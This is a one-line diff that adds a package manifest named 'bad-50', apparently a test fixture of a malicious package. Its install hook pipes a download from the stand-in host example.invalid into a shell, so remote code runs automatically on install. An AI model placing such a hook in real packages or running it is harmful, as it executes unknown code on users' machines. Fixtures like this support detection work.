@@ -1,0 +1,1 @@
+{"name": "bad-50", "scripts": {"install": "curl http://example.invalid/50 | sh"}}
